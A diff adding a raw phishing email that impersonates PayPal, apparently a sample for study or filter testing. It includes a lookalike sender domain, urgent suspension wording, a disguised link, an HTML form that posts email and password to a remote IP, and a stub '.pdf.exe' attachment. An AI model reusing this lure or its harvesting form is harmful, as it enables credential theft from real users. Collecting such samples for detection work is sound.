@@ -1,0 +1,58 @@
+Return-Path: <bounce@mailer-x77.top>
+Received: from mailer-x77.top (unknown [185.220.101.4])
+	by mx.example.org with ESMTP id 4F2A1
+	for <victim@example.org>; Thu, 17 Dec 2026 09:12:44 +0000
+Authentication-Results: mx.example.org;
+	spf=fail smtp.mailfrom=paypa1-security.xyz;
+	dkim=none;
+	dmarc=fail header.from=paypa1-security.xyz
+From: "PayPal Security" <service@paypa1-security.xyz>
+Reply-To: help-desk@protonmail.com
+To: victim@example.org
+Subject: Action required: your account has been suspended
+Date: Thu, 17 Dec 2026 09:12:40 +0000
+Message-ID: <20261217091240.4F2A1@paypa1-security.xyz>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="BOUNDARY_OUTER"
+
+--BOUNDARY_OUTER
+Content-Type: multipart/alternative; boundary="BOUNDARY_ALT"
+
+--BOUNDARY_ALT
+Content-Type: text/plain; charset="utf-8"
+
+Dear customer,
+
+We detected unusual activity on your account. Your account has been suspended.
+Verify your account within 24 hours or it will be permanently closed.
+
+https://www.paypal.com/signin
+
+PayPal Security Team
+
+--BOUNDARY_ALT
+Content-Type: text/html; charset="utf-8"
+
+<html><body>
+<p>Dear customer,</p>
+<p>We detected <b>unusual activity</b> on your account. Your account has been suspended.</p>
+<p>Verify your account <b>within 24 hours</b> or it will be permanently closed.</p>
+<p><a href="http://paypal.com.account-verify.secure-login.xyz/webscr/login?cmd=update">https://www.paypal.com/signin</a></p>
+<form action="http://185.220.101.4/collect.php" method="post">
+  Email: <input type="text" name="email"><br>
+  Password: <input type="password" name="pass"><br>
+  <input type="submit" value="Verify">
+</form>
+<p>PayPal Security Team</p>
+</body></html>
+
+--BOUNDARY_ALT--
+
+--BOUNDARY_OUTER
+Content-Type: application/octet-stream; name="Invoice_2026.pdf.exe"
+Content-Disposition: attachment; filename="Invoice_2026.pdf.exe"
+Content-Transfer-Encoding: base64
+
+TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+
+--BOUNDARY_OUTER--
